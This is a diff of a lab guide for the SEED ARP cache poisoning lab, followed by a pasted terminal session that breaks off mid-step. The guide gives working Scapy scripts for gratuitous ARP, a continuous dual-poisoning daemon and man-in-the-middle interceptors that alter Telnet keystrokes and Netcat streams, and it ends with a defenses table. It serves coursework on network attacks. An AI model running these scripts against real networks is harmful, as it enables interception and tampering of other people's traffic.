 print("[*] Broadcasting Gratuitous ARP packet for 10.9.0.6...")
 sendp(pkt, iface="eth0")
+EOF
+chmod +x volumes/task1c_gratuitous.py
 ```
 
-#### 📋 Execution & Verification
+#### Command & Flag Breakdown:
+
+- `dst="ff:ff:ff:ff:ff:ff"`: Broadcasts the frame to every host connected to the local switch/bridge.
+- `psrc=IP_B` and `pdst=IP_B`: Sets sender and target IP to the same value, matching the Gratuitous ARP standard signature.
+
+#### Step 2: Execution & Verification
 
 ```bash
-# Scenario 1: Existing cache entry → should SUCCEED
+# Scenario 1: Entry exists in cache
 # On Host A:
-ping -c 1 10.9.0.6             # Seed legitimate entry
+ping -c 1 10.9.0.6
 # On Host M:
 python3 /volumes/task1c_gratuitous.py
 # On Host A:
-arp -n   # Expect: 10.9.0.6 → 02:42:0a:09:00:69 ✅
+arp -n
+# Result: 10.9.0.6 mapped to 02:42:0a:09:00:69 ([PASSED])
 
-# Scenario 2: No cache entry → should FAIL
+# Scenario 2: Entry deleted from cache
 # On Host A:
-arp -d 10.9.0.6                # Remove B from cache
+arp -d 10.9.0.6
 # On Host M:
 python3 /volumes/task1c_gratuitous.py
 # On Host A:
-arp -n   # Expect: no entry for 10.9.0.6 ❌
-```
-
-> [!NOTE]
-> **Why broadcast matters:** Unlike Task 1.A (unicast to A only) or 1.B (unicast to A only), Gratuitous ARP **poisons all hosts simultaneously**. In a real attack on a larger subnet, one Gratuitous ARP packet poisons every device — far more efficient than sending individual unicast packets.
-
----
-
-## Section 4: Task 2 — MITM Attack on Telnet using ARP Cache Poisoning
-
-### 🧠 Concept: What Makes a Complete MITM
-
-Poisoning A's cache alone is not enough for MITM. If only A is poisoned:
-- A sends packets → M (thinking M is B) ✅
-- B sends replies → A directly (bypassing M) ❌ — M never sees B's responses
-
-For true MITM, **both** A and B must be poisoned:
-
-```
-BEFORE MITM:   A ←────────────────→ B    (direct)
-
-AFTER MITM:    A → M (thinking M=B)
-               B → M (thinking M=A)
-               M sees and can modify all traffic in both directions
-```
-
-Additionally, M needs **IP forwarding** enabled to avoid dropping intercepted packets (which would cause a denial-of-service, alerting the victim):
-
-```
-ip_forward=0  → M is a black hole: packets dropped, A and B lose connectivity
-ip_forward=1  → M routes packets: A and B connected normally, M in the middle
+arp -n
+# Result: Entry is absent ([FAILED])
 ```
 
 ---
 
-### Step 1: Continuous Dual Poisoning
+## 7. Task 2: MITM Attack on Telnet using ARP Cache Poisoning
 
-Linux ARP cache entries expire (typically 60 seconds). A single poisoning packet would be overwritten when A legitimately re-resolves B's MAC. The fix: **repeat the poison every 5 seconds** to stay ahead of cache expiry.
+### Concept: What Makes a Complete MITM
 
-#### 📝 Python Script: `mitm_poison.py`
-Create file `~/Downloads/Labsetup/volumes/mitm_poison.py`:
+To execute a true Man-in-the-Middle attack, traffic in **both directions** must traverse the attacker:
 
-```python
+- Poison Host A: Map `10.9.0.6` -> Host M's MAC.
+- Poison Host B: Map `10.9.0.5` -> Host M's MAC.
+
+Furthermore, Linux ARP cache entries naturally expire or refresh upon normal communication. A continuous daemon is required to maintain the poisoned state.
+
+---
+
+### Step 1: Continuous Dual Poisoning Daemon
+
+#### Create the Python Attack Script (`mitm_poison.py`)
+
+Execute on the SEED VM terminal inside `~/Downloads/Labsetup`:
+
+```bash
+cat << 'EOF' > volumes/mitm_poison.py
 #!/usr/bin/env python3
 import time
 from scapy.all import *
 
-IP_A = "10.9.0.5";  MAC_A = "02:42:0a:09:00:05"
-IP_B = "10.9.0.6";  MAC_B = "02:42:0a:09:00:06"
+IP_A = "10.9.0.5"
+MAC_A = "02:42:0a:09:00:05"
+
+IP_B = "10.9.0.6"
+MAC_B = "02:42:0a:09:00:06"
+
 MAC_M = "02:42:0a:09:00:69"
 
-# Poison A: "B is at M's MAC"
+# Packet 1: Tell Host A that B is at Host M
 pkt_A = Ether(src=MAC_M, dst=MAC_A) / ARP(op=2, psrc=IP_B, hwsrc=MAC_M, pdst=IP_A, hwdst=MAC_A)
-# Poison B: "A is at M's MAC"
+# Packet 2: Tell Host B that A is at Host M
 pkt_B = Ether(src=MAC_M, dst=MAC_B) / ARP(op=2, psrc=IP_A, hwsrc=MAC_M, pdst=IP_B, hwdst=MAC_B)
 
-print("[*] Starting dual ARP cache poisoning daemon (5s loop)...")
+print("[*] Starting dual ARP cache poisoning daemon (5-second loop)...")
 try:
     while True:
-        sendp(pkt_A, iface="eth0", verbose=False)   # verbose=False suppresses per-packet output
+        sendp(pkt_A, iface="eth0", verbose=False)
         sendp(pkt_B, iface="eth0", verbose=False)
-        time.sleep(5)                                # Wait 5 seconds between rounds
+        time.sleep(5)
 except KeyboardInterrupt:
-    print("\n[*] Stopped.")
+    print("\n[*] Poisoning daemon stopped.")
+EOF
+chmod +x volumes/mitm_poison.py
 ```
 
+#### Command & Flag Breakdown:
+
+- `cat << 'EOF' > volumes/mitm_poison.py`: Writes the dual poison daemon script into the shared `volumes/` directory.
+- `chmod +x volumes/mitm_poison.py`: Marks the daemon as executable.
+- `while True ... time.sleep(5)`: Sends poisoned ARP replies every 5 seconds to prevent cache timeout and legitimate refresh.
+
+#### Execution on Host M:
+
 ```bash
-# Run in background on Host M (& sends process to background)
+# Inside container hostM, start the poisoning script in the background
 docksh <hostM_id>
 python3 /volumes/mitm_poison.py &
 ```
 
-**`&` (background operator):**
-| Syntax | Meaning |
-|---|---|
-| `command &` | Run command in background — shell returns immediately, command continues |
-| `jobs` | List background jobs in current shell |
-| `fg` | Bring most recent background job back to foreground |
-| `kill %1` | Kill background job #1 |
-
 > [!TIP]
-> You can verify the cache is poisoned on both hosts at any time with `arp -n` inside each container.
+> The trailing `&` operator runs the process in the background. Use `jobs` to list active jobs and `kill %1` to terminate job number 1 when finished.
 
 ---
 
 ### Step 2: Testing with IP Forwarding Disabled (`ip_forward=0`)
 
+When a Linux host receives an IP packet addressed to another IP address, its behavior is governed by the `net.ipv4.ip_forward` kernel setting. If set to `0`, the packet is dropped immediately.
+
 ```bash
-# On Host M: Disable IP packet forwarding
+# On Host M: Disable kernel IP forwarding
 sysctl net.ipv4.ip_forward=0
-# (Or write directly: echo 0 > /proc/sys/net/ipv4/ip_forward)
 
 # On Host A: Attempt to ping Host B
 ping -c 4 10.9.0.6
 ```
 
-**`sysctl` breakdown:**
-| Part | Meaning |
-|---|---|
-| `sysctl` | Read/write kernel parameters at runtime (no reboot needed) |
-| `net.ipv4.ip_forward` | Kernel parameter: `1` = forward packets not destined for this host, `0` = drop them |
-| `=0` | Set to 0 (disable forwarding) |
-| `/proc/sys/net/ipv4/ip_forward` | The actual file backing this parameter |
+#### Expected Output on Host A:
 
-#### 🔍 Expected Output:
 ```text
 PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
 --- 10.9.0.6 ping statistics ---
 4 packets transmitted, 0 received, 100% packet loss, time 3072ms
 ```
-> **Analysis:** A's frames arrive at M. M's kernel sees `dst IP = 10.9.0.6` (not M's own IP), and with `ip_forward=0`, drops them. **Black hole effect**: A and B appear disconnected.
+
+#### Analysis:
+
+Host A addresses frames to Host M's MAC address. Host M inspects the packet, notices destination IP `10.9.0.6` is not local, and drops it. Host M acts as an accidental **black hole**.
 
 ---
 
 ### Step 3: Testing with IP Forwarding Enabled (`ip_forward=1`)
 
 ```bash
-# On Host M: Enable IP packet forwarding
+# On Host M: Enable kernel IP forwarding
 sysctl net.ipv4.ip_forward=1
 
-# On Host A: Ping Host B
+# On Host A: Ping Host B again
 ping -c 4 10.9.0.6
 ```
 
-#### 🔍 Expected Output:
+#### Expected Output on Host A:
+
 ```text
 64 bytes from 10.9.0.6: icmp_seq=1 ttl=63 time=0.812 ms
 64 bytes from 10.9.0.6: icmp_seq=2 ttl=63 time=0.795 ms
 ```
 
-> [!IMPORTANT]
-> **`ttl=63` is the smoking gun.** Normal direct ping gives `ttl=64` (default for Linux). Each router hop decrements TTL by 1. `ttl=63` proves the packet was **routed through Host M** — M is acting as a transparent router. Victims A and B see normal connectivity and have no indication of interception.
+#### Analysis:
 
-**TTL (Time To Live) explanation:**
-- IP packets are initialized with TTL=64 (Linux default)
-- Every router that forwards the packet decrements TTL by 1
-- If TTL reaches 0, the packet is dropped (prevents infinite loops)
-- Here: A sends TTL=64 → M receives (TTL=64), forwards → B receives (TTL=63) → B replies TTL=64 → M routes → A receives TTL=63
+The ping succeeds, but examine the Time-To-Live field: `ttl=63`. Under Linux, direct communication within a single subnet yields `ttl=64`. Because the packet was routed through Host M, the IP TTL field was decremented by 1, providing mathematical proof that Host M is actively routing traffic between A and B.
 
 ---
 
 ### Step 4: Live MITM Telnet Keystroke Tampering
 
-#### 🧠 Concept: How Telnet MITM Works
+#### Concept: Keystroke Interception & Loop Prevention
 
-Telnet sends **each keystroke as a separate TCP segment** (no line buffering by default). This makes it trivially interceptable:
+Telnet transmits data character-by-character as interactive keystrokes without line buffering. In this step, Host M intercepts keystrokes typed by Alice on Host A, replaces any alphanumeric character with `'Z'`, and forwards the modified packet to Host B.
 
-```
-A types 's':   A → TCP{data: b's'} → [M intercepts] → replaces with 'Z' → B
-B echoes 'Z':  B → TCP{data: b'Z'} → [M forwards untouched] → A sees 'Z'
-```
+**Preventing the Packet Storm Loop:**
+When Host M transmits a spoofed packet via `send()`, that packet appears on interface `eth0`. If Host M's sniffer captures its own transmitted packet, it will enter an infinite re-injection loop. We enforce a Berkeley Packet Filter (BPF): `tcp and (ether src MAC_A or ether src MAC_B)` so Scapy only captures frames originating from A or B, never from M.
 
-**The loop prevention problem:** When M re-sends the modified packet with `send()`, that packet goes back onto the wire on `eth0`. Without filtering, M's own `sniff()` would capture it again, re-process it, and send it again — infinite loop crashing the network. The BPF filter `ether src MAC_A or ether src MAC_B` captures ONLY frames whose Ethernet source MAC is A or B — never M's own frames.
+#### Step 1: Create the Python Attack Script (`mitm_telnet.py`)
 
-#### 📝 Python Script: `mitm_telnet.py`
-Create file `~/Downloads/Labsetup/volumes/mitm_telnet.py`:
+Execute on the SEED VM terminal inside `~/Downloads/Labsetup`:
 
-```python
+```bash
+cat << 'EOF' > volumes/mitm_telnet.py
 #!/usr/bin/env python3
 import re
 from scapy.all import *
 
-IP_A = "10.9.0.5";  MAC_A = "02:42:0a:09:00:05"
-IP_B = "10.9.0.6";  MAC_B = "02:42:0a:09:00:06"
+IP_A = "10.9.0.5"
+MAC_A = "02:42:0a:09:00:05"
+
+IP_B = "10.9.0.6"
+MAC_B = "02:42:0a:09:00:06"
 
 def spoof_pkt(pkt):
     if not (pkt.haslayer(IP) and pkt.haslayer(TCP)):
-        return                          # Ignore non-TCP/IP packets (ARP, etc.)
+        return
 
-    # Direction A→B: Replace typed characters with 'Z'
+    # Client (Host A) -> Server (Host B): Modify keystrokes
     if pkt[IP].src == IP_A and pkt[IP].dst == IP_B:
-        newpkt = IP(bytes(pkt[IP]))     # Rebuild IP packet from raw bytes (deep copy)
-        del(newpkt.chksum)              # Force Scapy to recalculate IP checksum
-        del(newpkt[TCP].payload)        # Remove original payload (we'll attach new one)
-        del(newpkt[TCP].chksum)         # Force Scapy to recalculate TCP checksum
+        newpkt = IP(bytes(pkt[IP]))
+        del(newpkt.chksum)
+        del(newpkt[TCP].payload)
+        del(newpkt[TCP].chksum)
 
         if pkt[TCP].payload:
-            data = pkt[TCP].payload.load                    # Raw bytes of keystroke
+            data = pkt[TCP].payload.load
             try:
-                text = data.decode('latin1')                # Decode to string
-                newtext = re.sub(r'[a-zA-Z0-9]', 'Z', text) # Replace all alphanumerics with Z
+                text = data.decode('latin1')
+                newtext = re.sub(r'[a-zA-Z0-9]', 'Z', text)
                 newdata = newtext.encode('latin1')
             except Exception:
-                newdata = b'Z' * len(data)                  # Fallback: replace byte-for-byte
+                newdata = b'Z' * len(data)
 
-            print(f"[A→B] Tampered: {data} → {newdata}")
-            send(newpkt/newdata, verbose=False)              # send() = Layer 3 send (IP level)
+            print(f"[A -> B] Tampered: {data} -> {newdata}")
+            send(newpkt/newdata, verbose=False)
         else:
-            send(newpkt, verbose=False)                     # ACK packets (no payload) — forward as-is
+            send(newpkt, verbose=False)
 
-    # Direction B→A: Forward echo response untouched
+    # Server (Host B) -> Client (Host A): Forward echo response untouched
     elif pkt[IP].src == IP_B and pkt[IP].dst == IP_A:
         newpkt = IP(bytes(pkt[IP]))
         del(newpkt.chksum)
         del(newpkt[TCP].chksum)
         send(newpkt, verbose=False)
 
-# BPF filter: Only capture frames from A or B — never M's own outgoing frames
-# This prevents the infinite re-injection loop
+# BPF Filter to prevent sniffing Host M's own re-injected frames
 f = f"tcp and (ether src {MAC_A} or ether src {MAC_B})"
-print(f"[*] Sniffing Telnet on eth0: {f}")
+print(f"[*] Sniffing Telnet traffic on eth0 with filter: {f}")
 sniff(iface='eth0', filter=f, prn=spoof_pkt)
+EOF
+chmod +x volumes/mitm_telnet.py
 ```
 
-**Key script concepts:**
-| Concept | Explanation |
-|---|---|
-| `IP(bytes(pkt[IP]))` | Deep-copy the IP layer by serializing to bytes and re-parsing — prevents modifying the original captured packet object |
-| `del(newpkt.chksum)` | Deleting a checksum field tells Scapy to auto-recompute it when the packet is sent |
-| `send()` vs `sendp()` | `send()` operates at Layer 3 (IP); `sendp()` at Layer 2 (Ethernet). Use `send()` here because we rebuilt at IP layer |
-| BPF filter `ether src MAC_A` | Berkeley Packet Filter — runs in kernel space for efficiency; only matching packets are delivered to Python |
-| `re.sub(r'[a-zA-Z0-9]', 'Z', text)` | Regex substitution: replace every letter or digit with `Z` |
+#### Command & Flag Breakdown:
 
-#### 📋 Execution Sequence:
+- `cat << 'EOF' > volumes/mitm_telnet.py`: Writes the Telnet keystroke modification script.
+- `del(newpkt.chksum)` / `del(newpkt[TCP].chksum)`: Clears existing checksums so Scapy recalculates valid checksums automatically upon transmission.
+- `f = f"tcp and (ether src {MAC_A} or ether src {MAC_B})"`: Restricts BPF capture to frames sourced from A or B, completely avoiding the infinite loop packet storm.
+
+#### Step 2: Execution Sequence
 
 ```bash
-# 1. Confirm mitm_poison.py is running in background on Host M
+# 1. Ensure mitm_poison.py is actively running in background on Host M
 
-# 2. On Host M: Enable forwarding so Telnet connection can be established
+# 2. On Host M: Temporarily enable IP forwarding so initial Telnet handshake connects
 sysctl net.ipv4.ip_forward=1
 
-# 3. On Host A: Connect to Host B via Telnet
-telnet 10.9.0.6        # Login: seed / Password: dees
+# 3. On Host A: Establish Telnet connection to Host B
+telnet 10.9.0.6
+# Log in with username 'seed' and password 'dees'
 
-# 4. Once logged in, on Host M: disable forwarding & start interceptor
-sysctl net.ipv4.ip_forward=0    # Drop forwarding so only spoof_pkt sends packets
+# 4. Once logged in, on Host M: Disable kernel forwarding and launch mitm_telnet.py
+sysctl net.ipv4.ip_forward=0
 python3 /volumes/mitm_telnet.py
 
-# 5. Type anything on Host A terminal: ls -la, cat secret.txt, etc.
+# 5. On Host A: Type commands into the Telnet shell (e.g., ls, pwd, cat)
 ```
 
-> [!NOTE]
-> Step 4 sets `ip_forward=0` AFTER the Telnet TCP connection is established. This disables kernel routing so the kernel doesn't forward the original packet AND our spoofed packet (which would cause duplicate delivery). `mitm_telnet.py` now handles all forwarding manually via `send()`.
+#### Expected Terminal Output on Host A:
 
-#### 🔍 Expected Output on Host A:
 ```text
 seed@hostB:~$ ZZZZZ
 ```
 
+Every character typed by the user is substituted with `Z` before arriving at Server B. Server B echoes `Z` back to Alice's terminal.
+
 ---
 
-## Section 5: Task 3 — MITM Attack on Netcat using ARP Cache Poisoning
+## 8. Task 3: MITM Attack on Netcat using ARP Cache Poisoning
 
-> **Objective:** Intercept Netcat TCP streams and replace the user's first name with a sequence of `'A'`s having **identical length** to avoid desynchronizing TCP sequence numbers.
+> **Objective:** Intercept a Netcat TCP data stream and substitute a personal name with an equal-length sequence of characters (e.g., replacing `'Shalin'` with `'AAAAAA'`) to preserve TCP sequence numbers.
 
-### 🧠 Concept: Why Length Must Be Preserved in TCP MITM
+### Concept: Why Length Preservation is Mandatory
 
-TCP is a **byte-stream protocol** with sequence numbers. Both endpoints track exactly how many bytes have been sent/received. If the attacker inserts or removes bytes, the sequence numbers diverge:
+TCP is a byte-stream connection governed by sequence and acknowledgment numbers. If an interceptor modifies payload length without rewriting and tracking all subsequent TCP sequence and acknowledgment numbers in both directions, the TCP state machine desynchronizes, resulting in retransmission storms and connection resets. By performing an exact byte-for-byte replacement, TCP sequence numbers remain perfectly synchronized.
 
-```
-A sends:   "Hello Shalin\n"   = 13 bytes    → seq advances by 13
-Attacker changes to: "Hello X\n"  = 8 bytes  → attacker seq says 13 sent, B receives 8
-                                               → TCP desync → connection reset
-```
+#### Step 1: Create the Python Attack Script (`mitm_nc.py`)
 
-**Solution:** Replace with **same-length** content. `"Shalin"` (6 chars) → `"AAAAAA"` (6 chars). Sequence numbers stay synchronized. Neither A nor B detects tampering.
+Execute on the SEED VM terminal inside `~/Downloads/Labsetup`:
 
-#### 📝 Python Script: `mitm_nc.py`
-Create file `~/Downloads/Labsetup/volumes/mitm_nc.py`:
-
-```python
+```bash
+cat << 'EOF' > volumes/mitm_nc.py
 #!/usr/bin/env python3
 import re
 from scapy.all import *
 
-IP_A = "10.9.0.5";  MAC_A = "02:42:0a:09:00:05"
-IP_B = "10.9.0.6";  MAC_B = "02:42:0a:09:00:06"
+IP_A = "10.9.0.5"
+MAC_A = "02:42:0a:09:00:05"
 
+IP_B = "10.9.0.6"
+MAC_B = "02:42:0a:09:00:06"
+
+# Name configuration (Ensure replacement matches target length exactly)
 TARGET_NAME = "Shalin"
-REPLACEMENT = "A" * len(TARGET_NAME)   # Critical: identical byte length!
-# "Shalin" (6 bytes) → "AAAAAA" (6 bytes)
+REPLACEMENT = "A" * len(TARGET_NAME)  # 6 characters -> 6 'A's
 
-print(f"[*] Targeting '{TARGET_NAME}' ({len(TARGET_NAME)} chars) → '{REPLACEMENT}'")
+print(f"[*] Targeting '{TARGET_NAME}' ({len(TARGET_NAME)} bytes) -> '{REPLACEMENT}'")
 
 def spoof_pkt(pkt):
     if not (pkt.haslayer(IP) and pkt.haslayer(TCP)):
         return
 
+    # Client (Host A) -> Server (Host B): Substitute target name
     if pkt[IP].src == IP_A and pkt[IP].dst == IP_B:
         newpkt = IP(bytes(pkt[IP]))
         del(newpkt.chksum)
@@ -731,119 +715,162 @@ def spoof_pkt(pkt):
                 if re.search(re.escape(TARGET_NAME), text, re.IGNORECASE):
                     newtext = re.sub(re.escape(TARGET_NAME), REPLACEMENT, text, flags=re.IGNORECASE)
                     newdata = newtext.encode('utf-8')
-                    print(f"\n[!] Replaced: {text.strip()} → {newtext.strip()}")
+                    print(f"\n[!] Replaced: {text.strip()} -> {newtext.strip()}")
                 else:
-                    newdata = data              # No match — forward original payload
-            except Exception as e:
+                    newdata = data
+            except Exception:
                 newdata = data
             send(newpkt/newdata, verbose=False)
         else:
             send(newpkt, verbose=False)
 
+    # Server (Host B) -> Client (Host A): Forward server messages untouched
     elif pkt[IP].src == IP_B and pkt[IP].dst == IP_A:
         newpkt = IP(bytes(pkt[IP]))
         del(newpkt.chksum)
         del(newpkt[TCP].chksum)
-        send(newpkt, verbose=False)             # Forward B's responses to A untouched
+        send(newpkt, verbose=False)
 
 f = f"tcp and (ether src {MAC_A} or ether src {MAC_B})"
 sniff(iface='eth0', filter=f, prn=spoof_pkt)
+EOF
+chmod +x volumes/mitm_nc.py
 ```
 
-**Differences from Telnet script:**
-| Aspect | Telnet (`mitm_telnet.py`) | Netcat (`mitm_nc.py`) |
-|---|---|---|
-| Payload size change | Yes (all chars → 1 `Z`) | **No** — exact length preserved |
-| Why size matters | Telnet is 1 char per segment, so `Z` is same length | Netcat sends full lines; name may be mid-string |
-| Replacement logic | `re.sub(r'[a-zA-Z0-9]', 'Z', ...)` | `re.sub(escape(name), 'A'*len(name), ...)` |
+#### Command & Flag Breakdown:
 
-#### 📋 Execution Sequence:
+- `cat << 'EOF' > volumes/mitm_nc.py`: Writes the Netcat stream interceptor script.
+- `TARGET_NAME = "Shalin"` / `REPLACEMENT = "A" * len(TARGET_NAME)`: Ensures the substituted string has exactly identical byte length, avoiding TCP sequence number drift.
+
+#### Step 2: Execution Sequence
 
 ```bash
-# 1. On Host B (Server): Start Netcat listener on port 9090
+# 1. On Host B (Server): Start Netcat listening on TCP port 9090
 nc -lp 9090
-# nc = netcat; -l = listen mode; -p 9090 = on port 9090
 
-# 2. On Host A (Client): Connect to Host B's Netcat listener
+# 2. On Host A (Client): Connect to Host B on port 9090
 nc 10.9.0.6 9090
 
-# 3. On Host M: Set ip_forward=0, run the interceptor
+# 3. On Host M: Set forwarding to 0 and run the Netcat MITM interceptor
 sysctl net.ipv4.ip_forward=0
 python3 /volumes/mitm_nc.py
 
-# 4. On Host A: Type messages containing your name
-# Type: Hello Shalin
-# Type: Author: Shalin
+# 4. On Host A: Type messages containing the targeted name:
+# Hello Shalin
+# Author: Shalin
 ```
 
-**`nc` command breakdown:**
-| Flag | Meaning |
-|---|---|
-| `nc -lp 9090` | Listen (`-l`) on port (`-p`) 9090 — waits for incoming TCP connection |
-| `nc 10.9.0.6 9090` | Connect to `10.9.0.6` on TCP port `9090` |
-| No flags | In connect mode (default), creates raw TCP bidirectional stream |
+#### Expected Output:
 
-#### 🔍 Expected Output:
-- **Host A typed:** `Hello Shalin`
-- **Host B received:** `Hello AAAAAA`
-- **Host M console logged:** `[!] Replaced: Hello Shalin → Hello AAAAAA`
-
-> [!IMPORTANT]
-> If Netcat uses UTF-8 and the name has multi-byte characters (e.g. accented), byte length ≠ character length. The script must replace by **byte count**, not character count. For ASCII names, they are equal.
+- **Host A Terminal:** Types `Hello Shalin`
+- **Host B Terminal:** Receives `Hello AAAAAA`
+- **Host M Terminal:** Logs `[!] Replaced: Hello Shalin -> Hello AAAAAA`
 
 ---
 
-## 🧠 Lab Learning Summary (Exam Quick Reference)
+## 9. Lab Learning Summary (Exam Quick Reference)
 
 ### ARP Attack Outcomes Matrix
 
-| Attack Type | Cache Entry Exists? | Result | Why |
-|---|---|---|---|
-| ARP Request (op=1) | Either | ✅ Poisons | Kernel caches sender IP/MAC on all received requests |
-| ARP Reply (op=2) | Yes | ✅ Poisons | Kernel updates existing entries from replies |
-| ARP Reply (op=2) | No | ❌ Fails | Kernel ignores unsolicited replies for unknown IPs |
-| Gratuitous ARP | Yes | ✅ Poisons | Treated same as reply; updates existing entries |
-| Gratuitous ARP | No | ❌ Fails | Same discard behavior as unsolicited reply |
+| Attack Type                      | Existing Cache Entry? | Result                  | Kernel Reason                                                    |
+| :------------------------------- | :-------------------- | :---------------------- | :--------------------------------------------------------------- |
+| **ARP Request (`op=1`)** | Either (Yes or No)    | [PASSED] Cache Updated  | Kernel optimistically caches sender IP/MAC on incoming requests  |
+| **ARP Reply (`op=2`)**   | Yes                   | [PASSED] Cache Updated  | Kernel accepts replies for IP addresses already in cache         |
+| **ARP Reply (`op=2`)**   | No                    | [FAILED] Packet Dropped | Kernel discards unsolicited replies if no pending request exists |
+| **Gratuitous ARP**         | Yes                   | [PASSED] Cache Updated  | Updates existing cache entry across broadcast domain             |
+| **Gratuitous ARP**         | No                    | [FAILED] Packet Dropped | Discarded under same logic as unsolicited replies                |
 
 ### Key Command Reference
 
-| Command | Purpose |
-|---|---|
-| `arp -n` | Show ARP cache (numeric, no DNS) |
-| `arp -d <IP>` | Delete ARP entry |
-| `ping -c N <IP>` | Send N ICMP pings (creates ARP entry) |
-| `sysctl net.ipv4.ip_forward=1` | Enable IP forwarding (transparent routing) |
-| `sysctl net.ipv4.ip_forward=0` | Disable IP forwarding (black hole) |
-| `ip address` | Show interfaces and their IPs |
-| `nc -lp <port>` | Netcat: listen on port |
-| `nc <ip> <port>` | Netcat: connect to host:port |
-| `telnet <ip>` | Telnet client (interactive terminal session) |
-| `docksh <id>` | Enter Docker container shell |
-| `python3 /volumes/<script>` | Run script from shared volume |
+| Command                          | Purpose                                               |
+| :------------------------------- | :---------------------------------------------------- |
+| `arp -n`                       | Display kernel ARP cache in numerical format (no DNS) |
+| `arp -d <IP>`                  | Flush / delete specific entry from ARP cache          |
+| `ping -c N <IP>`               | Transmit N ICMP Echo requests (seeds ARP entry)       |
+| `sysctl net.ipv4.ip_forward=1` | Enable kernel IP routing (transparent MITM)           |
+| `sysctl net.ipv4.ip_forward=0` | Disable kernel IP routing (packet blackholing)        |
+| `nc -lp <port>`                | Netcat: Listen on specified TCP port                  |
+| `nc <ip> <port>`               | Netcat: Connect to remote host and port               |
+| `telnet <ip>`                  | Telnet interactive terminal client                    |
+| `docksh <id>`                  | Open interactive root bash shell inside container     |
+| `python3 /volumes/<script>`    | Execute attack script from bind-mounted directory     |
 
-### Why This Attack Succeeds (Exam Answer Framework)
+### Why This Attack Succeeds (Exam Theoretical Framework)
 
-1. **ARP has no authentication** — any host can claim any IP-MAC mapping.
-2. **Stateless protocol** — no challenge-response; cache is updated on receipt.
-3. **Kernel trust model** — Linux optimistically caches received ARP data to reduce future queries.
-4. **Layer 2 scope** — switches forward frames by MAC address; once M has the right MAC entries, all frames are delivered to it without the switch knowing about the deception.
-5. **TCP is unaware of MAC layer** — TCP only cares about IP addresses, not which physical device delivers the frames.
+1. **Unauthenticated Protocol:** ARP frames lack cryptographic identity proof.
+2. **Stateless Nature:** Operating systems process ARP replies without requiring a recorded outgoing query.
+3. **Optimistic Caching:** Kernels record mapping data from incoming requests to optimize network overhead.
+4. **Separation of Layers:** IP routing and TCP connections assume Layer-2 delivery is faithful.
 
 ### Defenses Against ARP Poisoning
 
-| Defense | Mechanism | Limitation |
-|---|---|---|
-| **Dynamic ARP Inspection (DAI)** | Switch validates ARP packets against DHCP binding table | Requires managed switch |
-| **Static ARP entries** | `arp -s <IP> <MAC>` — permanently set entries | Doesn't scale; manual maintenance |
-| **ARP spoofing detection tools** | `arpwatch`, `XArp` — alert on MAC changes | Detection only, not prevention |
-| **Encrypted protocols** | TLS/SSH — data encrypted, MITM sees ciphertext only | Doesn't prevent interception, prevents reading |
-| **VLAN segmentation** | Isolate sensitive hosts on separate VLANs | Reduces attack surface |
+| Defense                                | Mechanism                                                        | Limitations                                            |
+| :------------------------------------- | :--------------------------------------------------------------- | :----------------------------------------------------- |
+| **Dynamic ARP Inspection (DAI)** | Network switches snoop DHCP bindings and drop forged ARP packets | Requires enterprise managed switches                   |
+| **Static ARP Entries**           | Hardcoding MAC addresses (`arp -s <ip> <mac>`)                 | Impractical to maintain across large networks          |
+| **Monitoring Tools**             | Daemons such as `arpwatch` alert on MAC changes                | Detection only; does not block attack in real time     |
+| **Encrypted Protocols**          | TLS/HTTPS and SSH protect payload confidentiality                | Attack can still intercept; cannot read or tamper data |
+| **VLAN Segmentation**            | Separates broadcast domains into isolated segments               | Confines ARP poisoning to the local VLAN               |
 
 ---
 
-## Section 6: Submission Deliverables
+## 10. Lab Report Deliverables Checklist
 
-- Detailed lab report with screenshots for Tasks 1.A, 1.B (Scenarios 1 & 2), 1.C (Scenarios 1 & 2), Task 2 (Steps 2, 3, 4), and Task 3.
-- Python code snippets with clear explanations of checksum recalculations and BPF filter optimizations.
-- Technical explanations of kernel ARP caching behavior and TCP sequence number synchronization.
-- For each task: **before** ARP cache state, **after** ARP cache state, and interpretation of the result.
+- [ ] Task 1.A: Screenshots of Host A ARP table before and after spoofed request.
+- [ ] Task 1.B: Screenshots of Scenario 1 (cache updated) vs Scenario 2 (reply ignored).
+- [ ] Task 1.C: Screenshots of Gratuitous ARP results under both scenarios.
+- [ ] Task 2 Steps 2 & 3: Ping packet loss comparison (`ip_forward=0` vs `ttl=63` with `ip_forward=1`).
+- [ ] Task 2 Step 4: Telnet session terminal capture showing `'s' -> 'Z'` modification.
+- [ ] Task 3: Netcat terminal capture showing byte-for-byte name substitution.
+- [ ] Technical explanations of checksum recalculation and BPF filter loop prevention.
+
+root@e9bfb83cc26b:/# exit
+exit
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ cat << 'EOF' > volumes/task1b_reply.py
+
+> #!/usr/bin/env python3
+> from scapy.all import *
+>
+> IP_A = "10.9.0.5"
+> MAC_A = "02:42:0a:09:00:05"
+>
+> IP_B = "10.9.0.6"
+> MAC_M = "02:42:0a:09:00:69"
+>
+> ether = Ether(src=MAC_M, dst=MAC_A)
+> arp = ARP(
+> op=2,                       # 2 = ARP Reply
+> psrc=IP_B,                  # Spoofed IP (claims to be Host B)
+> hwsrc=MAC_M,                # Attacker MAC (Host M)
+> pdst=IP_A,                  # Target IP (Host A)
+> hwdst=MAC_A                 # Target MAC (Host A)
+> )
+>
+> pkt = ether / arp
+> print("[*] Sending spoofed ARP Reply to Host A...")
+> sendp(pkt, iface="eth0")
+> EOF
+> [11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ chmod +x volumes/task1b_reply.py
+> [11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # 1. On Host A: Ping Host B once to generate a legitimate cache entry
+> [11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ ping -c 1 10.9.0.6
+> PING 10.9.0.6 (10.9.0.6) 56(84) bytes of data.
+> 64 bytes from 10.9.0.6: icmp_seq=1 ttl=64 time=0.167 ms
+
+--- 10.9.0.6 ping statistics ---
+1 packets transmitted, 1 received, 0% packet loss, time 0ms
+rtt min/avg/max/mdev = 0.167/0.167/0.167/0.000 ms
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ arp -n
+Address                  HWtype  HWaddress           Flags Mask            Iface
+10.9.0.6                 ether   02:42:0a:09:00:06   C                     br-d82a14c4711c
+10.0.2.2                 ether   52:54:00:12:35:00   C                     enp0s3
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$
+[11/28/26]seed@VM:~/.../Labsetup_APP_Cache$ # 2. On Host M: Send the spoofed reply
